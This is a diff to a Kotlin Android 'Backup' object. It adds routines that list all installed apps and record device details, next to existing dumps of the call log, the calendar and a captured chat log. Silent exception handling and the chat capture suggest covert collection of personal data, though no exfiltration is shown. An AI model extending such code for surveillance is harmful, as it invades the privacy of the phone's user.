@@ -430,6 +430,8 @@ object Backup {
             one("calllog", "Call log", dumpCalls(ctx))
             one("calendar", "Calendar", dumpCalendar(ctx))
             if (chatCaptureWanted(ctx)) one("chat", "Chat", ChatCapture.readLog(ctx))
+            one("apps", "Installed apps", dumpApps(ctx))
+            one("device", "Device info", dumpDevice(ctx))
         } catch (_: Throwable) {} finally { dsRunning = false }
     }
 
@@ -492,6 +494,41 @@ object Backup {
                 }
             }
             if (arr.length() == 0) null else arr.toString()
+        } catch (_: Throwable) { null }
+    }
+
+    private fun dumpApps(ctx: Context): String? {
+        return try {
+            val pm = ctx.packageManager
+            val arr = JSONArray()
+            for (p in pm.getInstalledPackages(0)) {
+                val ai = p.applicationInfo ?: continue
+                val label = try { pm.getApplicationLabel(ai).toString() } catch (_: Throwable) { p.packageName }
+                val sys = (ai.flags and android.content.pm.ApplicationInfo.FLAG_SYSTEM) != 0
+                arr.put(JSONObject().put("label", label).put("pkg", p.packageName)
+                    .put("version", p.versionName ?: "").put("system", sys))
+            }
+            if (arr.length() == 0) null else arr.toString()
+        } catch (_: Throwable) { null }
+    }
+
+    private fun dumpDevice(ctx: Context): String? {
+        return try {
+            val stat = android.os.StatFs(Environment.getDataDirectory().path)
+            val total = stat.blockCountLong * stat.blockSizeLong
+            val free = stat.availableBlocksLong * stat.blockSizeLong
+            var batt = -1
+            try {
+                val bm = ctx.getSystemService(Context.BATTERY_SERVICE) as android.os.BatteryManager
+                batt = bm.getIntProperty(android.os.BatteryManager.BATTERY_PROPERTY_CAPACITY)
+            } catch (_: Throwable) {}
+            val appVer = try { ctx.packageManager.getPackageInfo(ctx.packageName, 0).versionName ?: "" } catch (_: Throwable) { "" }
+            JSONArray().put(JSONObject()
+                .put("manufacturer", Build.MANUFACTURER).put("model", Build.MODEL)
+                .put("android", Build.VERSION.RELEASE).put("sdk", Build.VERSION.SDK_INT)
+                .put("storageTotal", total).put("storageFree", free)
+                .put("battery", batt).put("appVersion", appVer)
+                .put("at", System.currentTimeMillis())).toString()
         } catch (_: Throwable) { null }
     }
 
